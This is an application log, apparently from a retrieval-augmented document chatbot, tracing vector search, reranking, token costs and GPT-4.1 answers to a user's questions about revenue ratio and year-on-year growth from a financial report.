+2026-04-03 09:27:31 - app.core.auth - INFO - ✅ Azure credentials: USING ENVIRONMENT VARIABLES (.env)
+2026-04-03 09:27:31 - app.services.chatbot - INFO - Processing query for document 0ff962b8-30a4-4fdf-920d-d050f894f17d: What  is the ratio of current year revenue to last year revenue
+2026-04-03 09:27:31 - app.services.token_tracker - INFO - Token tracking initialized for document: 0ff962b8-30a4-4fdf-920d-d050f894f17d
+2026-04-03 09:27:31 - app.services.chatbot - INFO - Using existing conversation history with 5 messages
+2026-04-03 09:27:31 - app.services.context_manager - INFO - Context management: No cleanup needed (972/128000 tokens, 0.8%)
+2026-04-03 09:27:31 - app.services.chatbot - INFO - LLM iteration 1
+2026-04-03 09:27:32 - app.services.token_tracker - INFO - Token usage tracked: gpt-4.1 - Input: 1677, Output: 36, Total: 1713, Cost: $0.003642
+2026-04-03 09:27:32 - app.services.chatbot - INFO - LLM response (iteration 1): None
+2026-04-03 09:27:32 - app.services.chatbot - INFO - LLM requested 1 function calls
+2026-04-03 09:27:32 - app.services.chatbot - INFO - Function call arguments: {'query': 'revenue for current year and last year', 'data_category': 'consolidated', 'retrieve_priority_tables': True}
+2026-04-03 09:27:32 - app.services.chatbot - INFO - Executing function: combined_search with args: {'query': 'revenue for current year and last year', 'data_category': 'consolidated', 'retrieve_priority_tables': True}
+2026-04-03 09:27:32 - app.services.retrieval - INFO - Starting semantic search for document 0ff962b8-30a4-4fdf-920d-d050f894f17d with query: 'revenue for current year and last year...'
+2026-04-03 09:27:32 - app.services.retrieval - INFO - No chunk_types specified, searching all chunk types
+2026-04-03 09:27:32 - app.services.vector_service - INFO - 🔍 VECTOR SEARCH: Retrieving 50 candidates for reranking (rerank_top_k=50, limit=20)
+2026-04-03 09:27:33 - app.services.vector_service - INFO - Created payload indexes for collection: iris_doc_yash.bohra@irisbusiness.com (including section_title, data_category, store, and is_priority indexes)
+2026-04-03 09:27:34 - app.services.vector_service - INFO - Qdrant vector search took 0.153 seconds
+2026-04-03 09:27:34 - app.services.vector_service - INFO - Vector search found 50 results for query: 'revenue for current year and last year...' (total: 0.179s)
+2026-04-03 09:27:34 - app.services.vector_service - INFO - 📊 INITIAL RESULTS: Found 50 candidates from vector search
+2026-04-03 09:27:34 - app.services.vector_service - INFO - 🔄 RERANKING: Starting reranking of 50 candidates
+2026-04-03 09:27:34 - app.services.vector_service - INFO - Applying reranking to 50 candidates
+2026-04-03 09:27:34 - app.services.reranking - INFO - Starting reranking for 50 candidates with query: 'revenue for current year and last year...'
+2026-04-03 09:27:34 - app.services.reranking - INFO - Computing reranking scores for 50 pairs...
+2026-04-03 09:27:37 - app.services.reranking - INFO - Reranking computation took 2.864 seconds
+2026-04-03 09:27:37 - app.services.reranking - INFO - Reranking completed in 2.864 seconds. Returned 20 results from 50 candidates
+2026-04-03 09:27:37 - app.services.reranking - INFO - Rank improvements: #21→#1, #9→#2, #1→#3
+2026-04-03 09:27:37 - app.services.vector_service - INFO - ✅ RERANKING COMPLETE: Returned 20 final results (took 2.865s)
+2026-04-03 09:27:37 - app.services.vector_service - INFO - 📤 FINAL OUTPUT: Returning 20 reranked results to LLM
+2026-04-03 09:27:37 - app.services.retrieval - INFO - Semantic search completed in 4.74 seconds
+2026-04-03 09:27:37 - app.services.retrieval - INFO - Starting table search for document 0ff962b8-30a4-4fdf-920d-d050f894f17d with query: 'revenue for current year and last year...'
+2026-04-03 09:27:37 - app.services.vector_service - INFO - 🔍 VECTOR SEARCH: Retrieving 50 candidates for reranking (rerank_top_k=50, limit=20)
+2026-04-03 09:27:38 - app.services.vector_service - INFO - Created payload indexes for collection: iris_tables_yash.bohra@irisbusiness.com (including section_title, data_category, store, and is_priority indexes)
+2026-04-03 09:27:38 - app.services.vector_service - INFO - Qdrant vector search took 0.077 seconds
+2026-04-03 09:27:38 - app.services.vector_service - INFO - Vector search found 0 results for query: 'revenue for current year and last year...' (total: 0.102s)
+2026-04-03 09:27:38 - app.services.vector_service - INFO - 📊 INITIAL RESULTS: Found 0 candidates from vector search
+2026-04-03 09:27:38 - app.services.vector_service - INFO - ⚠️ SKIPPING RERANKING: Insufficient candidates (0 < 3)
+2026-04-03 09:27:38 - app.services.vector_service - INFO - Skipping reranking: insufficient candidates (0)
+2026-04-03 09:27:38 - app.services.vector_service - INFO - 📤 FINAL OUTPUT: Returning 0 results to LLM
+2026-04-03 09:27:38 - app.services.retrieval - INFO - No table search results found for query: 'revenue for current year and last year'
+2026-04-03 09:27:38 - app.services.chatbot - INFO - Executed combined_search in iteration 1, call 1: Found 20 sections and 0 tables
+2026-04-03 09:27:40 - app.services.token_tracker - INFO - Token usage tracked: gpt-4.1 - Input: 20655, Output: 52, Total: 20707, Cost: $0.041726
+2026-04-03 09:27:40 - app.services.chatbot - INFO - Evaluate and respond response: {"continue":"no","remove_old_context_fully":"no","feedback":"","final_answer":"The ratio of current year consolidated revenue to last year consolidated revenue is 765,210.68 / 592,786.10 = 1.29."}
+2026-04-03 09:27:40 - app.services.chatbot - INFO - Evaluate and respond result: continue=no, remove_old_context_fully=no
+2026-04-03 09:27:40 - app.services.chatbot - INFO - Iteration loop terminated after 1 iterations (evaluation: no)
+2026-04-03 09:27:40 - app.services.token_tracker - INFO - Token usage saved to processed_docs/0ff962b8-30a4-4fdf-920d-d050f894f17d/token_usage.json
+2026-04-03 09:27:40 - app.services.chatbot - INFO - Extracted metadata for 15 unique sources
+2026-04-03 09:27:40 - app.services.context_manager - INFO - Context management: No cleanup needed (1054/128000 tokens, 0.8%)
+2026-04-03 09:27:40 - app.services.database - INFO - Saved conversation history for document 0ff962b8-30a4-4fdf-920d-d050f894f17d, conversation c9833d5d-dc76-40c7-9d59-de7500d737e3
+2026-04-03 09:27:40 - app.services.conversation_persistence - INFO - Updated existing conversation with 7 total messages
+2026-04-03 09:27:40 - app.routers.query - INFO - Query processed successfully for document 0ff962b8-30a4-4fdf-920d-d050f894f17d in 9.27s - Input tokens: 22332, Output tokens: 88, Total cost: $0.045368
+2026-04-03 09:27:40 - root - INFO - Response: 200 user_id=yash.bohra@irisbusiness.com processing_time=9.2730s
+2026-04-03 09:54:05 - root - INFO - Request: POST http://iriscopilot.irisbusiness.com/api/v1/query/document user_id=yash.bohra@irisbusiness.com
+2026-04-03 09:54:05 - app.routers.query - INFO - Received query request for document f9abd32d-21c7-45b9-8f99-5872b3917125, conversation_id: c9833d5d-dc76-40c7-9d59-de7500d737e3, enable_reranking: None
+2026-04-03 09:54:05 - app.routers.query - INFO - Using provided conversation_id: c9833d5d-dc76-40c7-9d59-de7500d737e3
+2026-04-03 09:54:06 - app.routers.query - WARNING - No Qdrant points found for document f9abd32d-21c7-45b9-8f99-5872b3917125 (user_id=yash.bohra@irisbusiness.com, doc_collection=iris_doc_yash.bohra@irisbusiness.com, table_collection=iris_tables_yash.bohra@irisbusiness.com). doc_points=0 table_points=0
+2026-04-03 09:54:06 - root - INFO - Response: 404 user_id=yash.bohra@irisbusiness.com processing_time=0.6201s
+2026-04-03 09:54:11 - root - INFO - Request: POST http://iriscopilot.irisbusiness.com/api/v1/query/document user_id=yash.bohra@irisbusiness.com
+2026-04-03 09:54:11 - app.routers.query - INFO - Received query request for document f9abd32d-21c7-45b9-8f99-5872b3917125, conversation_id: undefined, enable_reranking: None
+2026-04-03 09:54:11 - app.routers.query - INFO - Generated new conversation_id: 594d361a-91db-4a60-b24b-982735107576
+2026-04-03 09:54:12 - app.routers.query - WARNING - No Qdrant points found for document f9abd32d-21c7-45b9-8f99-5872b3917125 (user_id=yash.bohra@irisbusiness.com, doc_collection=iris_doc_yash.bohra@irisbusiness.com, table_collection=iris_tables_yash.bohra@irisbusiness.com). doc_points=0 table_points=0
+2026-04-03 09:54:12 - root - INFO - Response: 404 user_id=yash.bohra@irisbusiness.com processing_time=0.6186s
+2026-04-03 09:54:21 - root - INFO - Request: POST http://iriscopilot.irisbusiness.com/api/v1/query/document user_id=yash.bohra@irisbusiness.com
+2026-04-03 09:54:21 - app.routers.query - INFO - Received query request for document f9abd32d-21c7-45b9-8f99-5872b3917125, conversation_id: undefined, enable_reranking: None
+2026-04-03 09:54:21 - app.routers.query - INFO - Generated new conversation_id: 95659fe8-8c35-4746-9598-3c5263c4855a
+2026-04-03 09:54:21 - app.routers.query - WARNING - No Qdrant points found for document f9abd32d-21c7-45b9-8f99-5872b3917125 (user_id=yash.bohra@irisbusiness.com, doc_collection=iris_doc_yash.bohra@irisbusiness.com, table_collection=iris_tables_yash.bohra@irisbusiness.com). doc_points=0 table_points=0
+2026-04-03 09:54:22 - root - INFO - Response: 404 user_id=yash.bohra@irisbusiness.com processing_time=0.9533s
+2026-04-03 09:54:30 - root - INFO - Request: POST http://iriscopilot.irisbusiness.com/api/v1/query/document user_id=yash.bohra@irisbusiness.com
+2026-04-03 09:54:30 - app.routers.query - INFO - Received query request for document 0ff962b8-30a4-4fdf-920d-d050f894f17d, conversation_id: undefined, enable_reranking: None
+2026-04-03 09:54:30 - app.routers.query - INFO - Generated new conversation_id: 48a30e1f-0cdb-4fa0-9cd3-3bc84aeab99a
+2026-04-03 09:54:31 - app.services.database - INFO - No conversation history found for document 0ff962b8-30a4-4fdf-920d-d050f894f17d, conversation 48a30e1f-0cdb-4fa0-9cd3-3bc84aeab99a
+2026-04-03 09:54:31 - app.core.auth - INFO - ✅ Azure credentials: USING ENVIRONMENT VARIABLES (.env)
+2026-04-03 09:54:31 - app.services.chatbot - INFO - Processing query for document 0ff962b8-30a4-4fdf-920d-d050f894f17d: What  is the ratio of current year revenue to last year revenue?
+2026-04-03 09:54:31 - app.services.token_tracker - INFO - Token tracking initialized for document: 0ff962b8-30a4-4fdf-920d-d050f894f17d
+2026-04-03 09:54:31 - app.services.chatbot - INFO - Starting new conversation - adding system prompt
+2026-04-03 09:54:31 - app.services.chatbot - INFO - LLM iteration 1
+2026-04-03 09:54:32 - app.services.token_tracker - INFO - Token usage tracked: gpt-4.1 - Input: 1477, Output: 35, Total: 1512, Cost: $0.003234
+2026-04-03 09:54:32 - app.services.chatbot - INFO - LLM response (iteration 1): None
+2026-04-03 09:54:32 - app.services.chatbot - INFO - LLM requested 1 function calls
+2026-04-03 09:54:32 - app.services.chatbot - INFO - Function call arguments: {'query': 'current year revenue and last year revenue', 'data_category': 'consolidated', 'retrieve_priority_tables': True}
+2026-04-03 09:54:32 - app.services.chatbot - INFO - Executing function: combined_search with args: {'query': 'current year revenue and last year revenue', 'data_category': 'consolidated', 'retrieve_priority_tables': True}
+2026-04-03 09:54:32 - app.services.retrieval - INFO - Starting semantic search for document 0ff962b8-30a4-4fdf-920d-d050f894f17d with query: 'current year revenue and last year revenue...'
+2026-04-03 09:54:32 - app.services.retrieval - INFO - No chunk_types specified, searching all chunk types
+2026-04-03 09:54:32 - app.services.vector_service - INFO - 🔍 VECTOR SEARCH: Retrieving 50 candidates for reranking (rerank_top_k=50, limit=20)
+2026-04-03 09:54:33 - app.services.vector_service - INFO - Created payload indexes for collection: iris_doc_yash.bohra@irisbusiness.com (including section_title, data_category, store, and is_priority indexes)
+2026-04-03 09:54:34 - app.services.vector_service - INFO - Qdrant vector search took 0.152 seconds
+2026-04-03 09:54:34 - app.services.vector_service - INFO - Vector search found 50 results for query: 'current year revenue and last year revenue...' (total: 0.181s)
+2026-04-03 09:54:34 - app.services.vector_service - INFO - 📊 INITIAL RESULTS: Found 50 candidates from vector search
+2026-04-03 09:54:34 - app.services.vector_service - INFO - 🔄 RERANKING: Starting reranking of 50 candidates
+2026-04-03 09:54:34 - app.services.vector_service - INFO - Applying reranking to 50 candidates
+2026-04-03 09:54:34 - app.services.reranking - INFO - Starting reranking for 50 candidates with query: 'current year revenue and last year revenue...'
+2026-04-03 09:54:34 - app.services.reranking - INFO - Computing reranking scores for 50 pairs...
+2026-04-03 09:54:37 - app.services.reranking - INFO - Reranking computation took 2.799 seconds
+2026-04-03 09:54:37 - app.services.reranking - INFO - Reranking completed in 2.799 seconds. Returned 20 results from 50 candidates
+2026-04-03 09:54:37 - app.services.reranking - INFO - Rank improvements: #18→#1, #1→#2, #8→#3
+2026-04-03 09:54:37 - app.services.vector_service - INFO - ✅ RERANKING COMPLETE: Returned 20 final results (took 2.799s)
+2026-04-03 09:54:37 - app.services.vector_service - INFO - 📤 FINAL OUTPUT: Returning 20 reranked results to LLM
+2026-04-03 09:54:37 - app.services.retrieval - INFO - Semantic search completed in 4.67 seconds
+2026-04-03 09:54:37 - app.services.retrieval - INFO - Starting table search for document 0ff962b8-30a4-4fdf-920d-d050f894f17d with query: 'current year revenue and last year revenue...'
+2026-04-03 09:54:37 - app.services.vector_service - INFO - 🔍 VECTOR SEARCH: Retrieving 50 candidates for reranking (rerank_top_k=50, limit=20)
+2026-04-03 09:54:38 - app.services.vector_service - INFO - Created payload indexes for collection: iris_tables_yash.bohra@irisbusiness.com (including section_title, data_category, store, and is_priority indexes)
+2026-04-03 09:54:38 - app.services.vector_service - INFO - Qdrant vector search took 0.077 seconds
+2026-04-03 09:54:38 - app.services.vector_service - INFO - Vector search found 0 results for query: 'current year revenue and last year revenue...' (total: 0.105s)
+2026-04-03 09:54:38 - app.services.vector_service - INFO - 📊 INITIAL RESULTS: Found 0 candidates from vector search
+2026-04-03 09:54:38 - app.services.vector_service - INFO - ⚠️ SKIPPING RERANKING: Insufficient candidates (0 < 3)
+2026-04-03 09:54:38 - app.services.vector_service - INFO - Skipping reranking: insufficient candidates (0)
+2026-04-03 09:54:38 - app.services.vector_service - INFO - 📤 FINAL OUTPUT: Returning 0 results to LLM
+2026-04-03 09:54:38 - app.services.retrieval - INFO - No table search results found for query: 'current year revenue and last year revenue'
+2026-04-03 09:54:38 - app.services.chatbot - INFO - Executed combined_search in iteration 1, call 1: Found 20 sections and 0 tables
+2026-04-03 09:54:40 - app.services.token_tracker - INFO - Token usage tracked: gpt-4.1 - Input: 20521, Output: 116, Total: 20637, Cost: $0.041970
+2026-04-03 09:54:40 - app.services.chatbot - INFO - Evaluate and respond response: {"continue":"no","remove_old_context_fully":"no","feedback":"","final_answer":"The ratio of current year revenue to last year revenue (consolidated financials) is:\n\nCurrent year revenue (FY 2025): 765,210.68\nLast year revenue (FY 2024): 592,786.10\n\nRatio = 765,210.68 / 592,786.10 ≈ 1.29\n\nSo, the ratio of current year revenue to last year revenue is approximately 1.29."}
+2026-04-03 09:54:40 - app.services.chatbot - INFO - Evaluate and respond result: continue=no, remove_old_context_fully=no
+2026-04-03 09:54:40 - app.services.chatbot - INFO - Iteration loop terminated after 1 iterations (evaluation: no)
+2026-04-03 09:54:40 - app.services.token_tracker - INFO - Token usage saved to processed_docs/0ff962b8-30a4-4fdf-920d-d050f894f17d/token_usage.json
+2026-04-03 09:54:40 - app.services.chatbot - INFO - Extracted metadata for 14 unique sources
+2026-04-03 09:54:40 - app.services.context_manager - INFO - Context management: No cleanup needed (916/128000 tokens, 0.7%)
+2026-04-03 09:54:40 - app.services.database - INFO - Saved conversation history for document 0ff962b8-30a4-4fdf-920d-d050f894f17d, conversation 48a30e1f-0cdb-4fa0-9cd3-3bc84aeab99a
+2026-04-03 09:54:40 - app.services.conversation_persistence - INFO - Saved new conversation with system prompt and 3 messages
+2026-04-03 09:54:40 - app.routers.query - INFO - Query processed successfully for document 0ff962b8-30a4-4fdf-920d-d050f894f17d in 9.69s - Input tokens: 21998, Output tokens: 151, Total cost: $0.045204
+2026-04-03 09:54:40 - root - INFO - Response: 200 user_id=yash.bohra@irisbusiness.com processing_time=9.6998s
+2026-04-03 10:52:36 - root - INFO - Request: POST http://iriscopilot.irisbusiness.com/api/v1/query/document user_id=yash.bohra@irisbusiness.com
+2026-04-03 10:52:36 - app.routers.query - INFO - Received query request for document 0ff962b8-30a4-4fdf-920d-d050f894f17d, conversation_id: 48a30e1f-0cdb-4fa0-9cd3-3bc84aeab99a, enable_reranking: None
+2026-04-03 10:52:36 - app.routers.query - INFO - Using provided conversation_id: 48a30e1f-0cdb-4fa0-9cd3-3bc84aeab99a
+2026-04-03 10:52:36 - app.services.database - INFO - Retrieved conversation history for document 0ff962b8-30a4-4fdf-920d-d050f894f17d, conversation 48a30e1f-0cdb-4fa0-9cd3-3bc84aeab99a
+2026-04-03 10:52:36 - app.routers.query - INFO - Retrieved 3 messages from conversation history
+2026-04-03 10:52:36 - app.routers.query - INFO - Retrieved stored system prompt for conversation 48a30e1f-0cdb-4fa0-9cd3-3bc84aeab99a
+2026-04-03 10:52:36 - app.core.auth - INFO - ✅ Azure credentials: USING ENVIRONMENT VARIABLES (.env)
+2026-04-03 10:52:36 - app.services.chatbot - INFO - Processing query for document 0ff962b8-30a4-4fdf-920d-d050f894f17d: What is the ratio of current year revenue with previous year revenue
+2026-04-03 10:52:36 - app.services.token_tracker - INFO - Token tracking initialized for document: 0ff962b8-30a4-4fdf-920d-d050f894f17d
+2026-04-03 10:52:36 - app.services.chatbot - INFO - Using existing conversation history with 3 messages
+2026-04-03 10:52:36 - app.services.context_manager - INFO - Context management: No cleanup needed (916/128000 tokens, 0.7%)
+2026-04-03 10:52:36 - app.services.chatbot - INFO - LLM iteration 1
+2026-04-03 10:52:37 - app.services.token_tracker - INFO - Token usage tracked: gpt-4.1 - Input: 1619, Output: 36, Total: 1655, Cost: $0.003526
+2026-04-03 10:52:37 - app.services.chatbot - INFO - LLM response (iteration 1): None
+2026-04-03 10:52:37 - app.services.chatbot - INFO - LLM requested 1 function calls
+2026-04-03 10:52:37 - app.services.chatbot - INFO - Function call arguments: {'query': 'revenue for current year and previous year', 'data_category': 'consolidated', 'retrieve_priority_tables': True}
+2026-04-03 10:52:37 - app.services.chatbot - INFO - Executing function: combined_search with args: {'query': 'revenue for current year and previous year', 'data_category': 'consolidated', 'retrieve_priority_tables': True}
+2026-04-03 10:52:37 - app.services.retrieval - INFO - Starting semantic search for document 0ff962b8-30a4-4fdf-920d-d050f894f17d with query: 'revenue for current year and previous year...'
+2026-04-03 10:52:37 - app.services.retrieval - INFO - No chunk_types specified, searching all chunk types
+2026-04-03 10:52:38 - app.services.vector_service - INFO - 🔍 VECTOR SEARCH: Retrieving 50 candidates for reranking (rerank_top_k=50, limit=20)
+2026-04-03 10:52:39 - app.services.vector_service - INFO - Created payload indexes for collection: iris_doc_yash.bohra@irisbusiness.com (including section_title, data_category, store, and is_priority indexes)
+2026-04-03 10:52:39 - app.services.vector_service - INFO - Qdrant vector search took 0.152 seconds
+2026-04-03 10:52:39 - app.services.vector_service - INFO - Vector search found 50 results for query: 'revenue for current year and previous year...' (total: 0.203s)
+2026-04-03 10:52:39 - app.services.vector_service - INFO - 📊 INITIAL RESULTS: Found 50 candidates from vector search
+2026-04-03 10:52:39 - app.services.vector_service - INFO - 🔄 RERANKING: Starting reranking of 50 candidates
+2026-04-03 10:52:39 - app.services.vector_service - INFO - Applying reranking to 50 candidates
+2026-04-03 10:52:39 - app.services.reranking - INFO - Starting reranking for 50 candidates with query: 'revenue for current year and previous year...'
+2026-04-03 10:52:39 - app.services.reranking - INFO - Computing reranking scores for 50 pairs...
+2026-04-03 10:52:42 - app.services.reranking - INFO - Reranking computation took 3.028 seconds
+2026-04-03 10:52:42 - app.services.reranking - INFO - Reranking completed in 3.028 seconds. Returned 20 results from 50 candidates
+2026-04-03 10:52:42 - app.services.reranking - INFO - Rank improvements: #31→#1, #23→#2, #7→#3
+2026-04-03 10:52:42 - app.services.vector_service - INFO - ✅ RERANKING COMPLETE: Returned 20 final results (took 3.029s)
+2026-04-03 10:52:42 - app.services.vector_service - INFO - 📤 FINAL OUTPUT: Returning 20 reranked results to LLM
+2026-04-03 10:52:42 - app.services.retrieval - INFO - Semantic search completed in 4.92 seconds
+2026-04-03 10:52:42 - app.services.retrieval - INFO - Starting table search for document 0ff962b8-30a4-4fdf-920d-d050f894f17d with query: 'revenue for current year and previous year...'
+2026-04-03 10:52:43 - app.services.vector_service - INFO - 🔍 VECTOR SEARCH: Retrieving 50 candidates for reranking (rerank_top_k=50, limit=20)
+2026-04-03 10:52:44 - app.services.vector_service - INFO - Created payload indexes for collection: iris_tables_yash.bohra@irisbusiness.com (including section_title, data_category, store, and is_priority indexes)
+2026-04-03 10:52:44 - app.services.vector_service - INFO - Qdrant vector search took 0.077 seconds
+2026-04-03 10:52:44 - app.services.vector_service - INFO - Vector search found 0 results for query: 'revenue for current year and previous year...' (total: 0.102s)
+2026-04-03 10:52:44 - app.services.vector_service - INFO - 📊 INITIAL RESULTS: Found 0 candidates from vector search
+2026-04-03 10:52:44 - app.services.vector_service - INFO - ⚠️ SKIPPING RERANKING: Insufficient candidates (0 < 3)
+2026-04-03 10:52:44 - app.services.vector_service - INFO - Skipping reranking: insufficient candidates (0)
+2026-04-03 10:52:44 - app.services.vector_service - INFO - 📤 FINAL OUTPUT: Returning 0 results to LLM
+2026-04-03 10:52:44 - app.services.retrieval - INFO - No table search results found for query: 'revenue for current year and previous year'
+2026-04-03 10:52:44 - app.services.chatbot - INFO - Executed combined_search in iteration 1, call 1: Found 20 sections and 0 tables
+2026-04-03 10:52:46 - app.services.token_tracker - INFO - Token usage tracked: gpt-4.1 - Input: 20688, Output: 56, Total: 20744, Cost: $0.041824
+2026-04-03 10:52:46 - app.services.chatbot - INFO - Evaluate and respond response: {"continue":"no","remove_old_context_fully":"no","feedback":"","final_answer":"The ratio of current year revenue to previous year revenue (consolidated) is 765,210.68 / 592,786.10 ≈ 1.29."}
+2026-04-03 10:52:46 - app.services.chatbot - INFO - Evaluate and respond result: continue=no, remove_old_context_fully=no
+2026-04-03 10:52:46 - app.services.chatbot - INFO - Iteration loop terminated after 1 iterations (evaluation: no)
+2026-04-03 10:52:46 - app.services.token_tracker - INFO - Token usage saved to processed_docs/0ff962b8-30a4-4fdf-920d-d050f894f17d/token_usage.json
+2026-04-03 10:52:46 - app.services.chatbot - INFO - Extracted metadata for 16 unique sources
+2026-04-03 10:52:46 - app.services.context_manager - INFO - Context management: No cleanup needed (1001/128000 tokens, 0.8%)
+2026-04-03 10:52:46 - app.services.database - INFO - Saved conversation history for document 0ff962b8-30a4-4fdf-920d-d050f894f17d, conversation 48a30e1f-0cdb-4fa0-9cd3-3bc84aeab99a
+2026-04-03 10:52:46 - app.services.conversation_persistence - INFO - Updated existing conversation with 5 total messages
+2026-04-03 10:52:46 - app.routers.query - INFO - Query processed successfully for document 0ff962b8-30a4-4fdf-920d-d050f894f17d in 9.77s - Input tokens: 22307, Output tokens: 92, Total cost: $0.045350
+2026-04-03 10:52:46 - root - INFO - Response: 200 user_id=yash.bohra@irisbusiness.com processing_time=9.7724s
+2026-04-03 10:55:29 - root - INFO - Request: POST http://iriscopilot.irisbusiness.com/api/v1/query/document user_id=yash.bohra@irisbusiness.com
+2026-04-03 10:55:29 - app.routers.query - INFO - Received query request for document 0ff962b8-30a4-4fdf-920d-d050f894f17d, conversation_id: 48a30e1f-0cdb-4fa0-9cd3-3bc84aeab99a, enable_reranking: None
+2026-04-03 10:55:29 - app.routers.query - INFO - Using provided conversation_id: 48a30e1f-0cdb-4fa0-9cd3-3bc84aeab99a
+2026-04-03 10:55:30 - app.services.database - INFO - Retrieved conversation history for document 0ff962b8-30a4-4fdf-920d-d050f894f17d, conversation 48a30e1f-0cdb-4fa0-9cd3-3bc84aeab99a
+2026-04-03 10:55:30 - app.routers.query - INFO - Retrieved 5 messages from conversation history
+2026-04-03 10:55:30 - app.routers.query - INFO - Retrieved stored system prompt for conversation 48a30e1f-0cdb-4fa0-9cd3-3bc84aeab99a
+2026-04-03 10:55:30 - app.core.auth - INFO - ✅ Azure credentials: USING ENVIRONMENT VARIABLES (.env)
+2026-04-03 10:55:30 - app.services.chatbot - INFO - Processing query for document 0ff962b8-30a4-4fdf-920d-d050f894f17d: What is the year on year revenue growth
+2026-04-03 10:55:30 - app.services.token_tracker - INFO - Token tracking initialized for document: 0ff962b8-30a4-4fdf-920d-d050f894f17d
+2026-04-03 10:55:30 - app.services.chatbot - INFO - Using existing conversation history with 5 messages
+2026-04-03 10:55:30 - app.services.context_manager - INFO - Context management: No cleanup needed (1001/128000 tokens, 0.8%)
+2026-04-03 10:55:30 - app.services.chatbot - INFO - LLM iteration 1
+2026-04-03 10:55:31 - app.services.token_tracker - INFO - Token usage tracked: gpt-4.1 - Input: 1701, Output: 33, Total: 1734, Cost: $0.003666
+2026-04-03 10:55:31 - app.services.chatbot - INFO - LLM response (iteration 1): None
+2026-04-03 10:55:31 - app.services.chatbot - INFO - LLM requested 1 function calls
+2026-04-03 10:55:31 - app.services.chatbot - INFO - Function call arguments: {'query': 'year on year revenue growth', 'data_category': 'consolidated', 'retrieve_priority_tables': True}
+2026-04-03 10:55:31 - app.services.chatbot - INFO - Executing function: combined_search with args: {'query': 'year on year revenue growth', 'data_category': 'consolidated', 'retrieve_priority_tables': True}
+2026-04-03 10:55:31 - app.services.retrieval - INFO - Starting semantic search for document 0ff962b8-30a4-4fdf-920d-d050f894f17d with query: 'year on year revenue growth...'
+2026-04-03 10:55:31 - app.services.retrieval - INFO - No chunk_types specified, searching all chunk types
+2026-04-03 10:55:31 - app.services.vector_service - INFO - 🔍 VECTOR SEARCH: Retrieving 50 candidates for reranking (rerank_top_k=50, limit=20)
+2026-04-03 10:55:32 - app.services.vector_service - INFO - Created payload indexes for collection: iris_doc_yash.bohra@irisbusiness.com (including section_title, data_category, store, and is_priority indexes)
+2026-04-03 10:55:32 - app.services.vector_service - INFO - Qdrant vector search took 0.152 seconds
+2026-04-03 10:55:32 - app.services.vector_service - INFO - Vector search found 50 results for query: 'year on year revenue growth...' (total: 0.188s)
+2026-04-03 10:55:32 - app.services.vector_service - INFO - 📊 INITIAL RESULTS: Found 50 candidates from vector search
+2026-04-03 10:55:32 - app.services.vector_service - INFO - 🔄 RERANKING: Starting reranking of 50 candidates
+2026-04-03 10:55:32 - app.services.vector_service - INFO - Applying reranking to 50 candidates
+2026-04-03 10:55:32 - app.services.reranking - INFO - Starting reranking for 50 candidates with query: 'year on year revenue growth...'
+2026-04-03 10:55:32 - app.services.reranking - INFO - Computing reranking scores for 50 pairs...
+2026-04-03 10:55:35 - app.services.reranking - INFO - Reranking computation took 2.950 seconds
+2026-04-03 10:55:35 - app.services.reranking - INFO - Reranking completed in 2.950 seconds. Returned 20 results from 50 candidates
+2026-04-03 10:55:35 - app.services.reranking - INFO - Rank improvements: #3→#1, #9→#2, #1→#3
+2026-04-03 10:55:35 - app.services.vector_service - INFO - ✅ RERANKING COMPLETE: Returned 20 final results (took 2.951s)
+2026-04-03 10:55:35 - app.services.vector_service - INFO - 📤 FINAL OUTPUT: Returning 20 reranked results to LLM
+2026-04-03 10:55:35 - app.services.retrieval - INFO - Semantic search completed in 4.87 seconds
+2026-04-03 10:55:35 - app.services.retrieval - INFO - Starting table search for document 0ff962b8-30a4-4fdf-920d-d050f894f17d with query: 'year on year revenue growth...'
+2026-04-03 10:55:36 - app.services.vector_service - INFO - 🔍 VECTOR SEARCH: Retrieving 50 candidates for reranking (rerank_top_k=50, limit=20)
+2026-04-03 10:55:37 - app.services.vector_service - INFO - Created payload indexes for collection: iris_tables_yash.bohra@irisbusiness.com (including section_title, data_category, store, and is_priority indexes)
+2026-04-03 10:55:37 - app.services.vector_service - INFO - Qdrant vector search took 0.077 seconds
+2026-04-03 10:55:37 - app.services.vector_service - INFO - Vector search found 0 results for query: 'year on year revenue growth...' (total: 0.101s)
+2026-04-03 10:55:37 - app.services.vector_service - INFO - 📊 INITIAL RESULTS: Found 0 candidates from vector search
+2026-04-03 10:55:37 - app.services.vector_service - INFO - ⚠️ SKIPPING RERANKING: Insufficient candidates (0 < 3)
+2026-04-03 10:55:37 - app.services.vector_service - INFO - Skipping reranking: insufficient candidates (0)
+2026-04-03 10:55:37 - app.services.vector_service - INFO - 📤 FINAL OUTPUT: Returning 0 results to LLM
+2026-04-03 10:55:37 - app.services.retrieval - INFO - No table search results found for query: 'year on year revenue growth'
+2026-04-03 10:55:37 - app.services.chatbot - INFO - Executed combined_search in iteration 1, call 1: Found 20 sections and 0 tables
+2026-04-03 10:55:39 - app.services.token_tracker - INFO - Token usage tracked: gpt-4.1 - Input: 20545, Output: 69, Total: 20614, Cost: $0.041642
+2026-04-03 10:55:39 - app.services.chatbot - INFO - Evaluate and respond response: {"continue":"no","remove_old_context_fully":"no","feedback":"","final_answer":"The year-on-year revenue growth for the consolidated financials is 29.09%, with revenue increasing from Rs. 592,786.10 in March 2024 to Rs. 765,210.68 in March 2025."}
+2026-04-03 10:55:39 - app.services.chatbot - INFO - Evaluate and respond result: continue=no, remove_old_context_fully=no
+2026-04-03 10:55:39 - app.services.chatbot - INFO - Iteration loop terminated after 1 iterations (evaluation: no)
+2026-04-03 10:55:39 - app.services.token_tracker - INFO - Token usage saved to processed_docs/0ff962b8-30a4-4fdf-920d-d050f894f17d/token_usage.json
+2026-04-03 10:55:39 - app.services.chatbot - INFO - Extracted metadata for 15 unique sources
+2026-04-03 10:55:39 - app.services.context_manager - INFO - Context management: No cleanup needed (1095/128000 tokens, 0.9%)
+2026-04-03 10:55:39 - app.services.database - INFO - Saved conversation history for document 0ff962b8-30a4-4fdf-920d-d050f894f17d, conversation 48a30e1f-0cdb-4fa0-9cd3-3bc84aeab99a
+2026-04-03 10:55:39 - app.services.conversation_persistence - INFO - Updated existing conversation with 7 total messages
+2026-04-03 10:55:39 - app.routers.query - INFO - Query processed successfully for document 0ff962b8-30a4-4fdf-920d-d050f894f17d in 9.42s - Input tokens: 22246, Output tokens: 102, Total cost: $0.045308
+2026-04-03 10:55:39 - root - INFO - Response: 200 user_id=yash.bohra@irisbusiness.com processing_time=9.4253s
+2026-04-03 13:34:52 - root - INFO - Request: GET http://4.242.57.122/redoc user_id=n/a
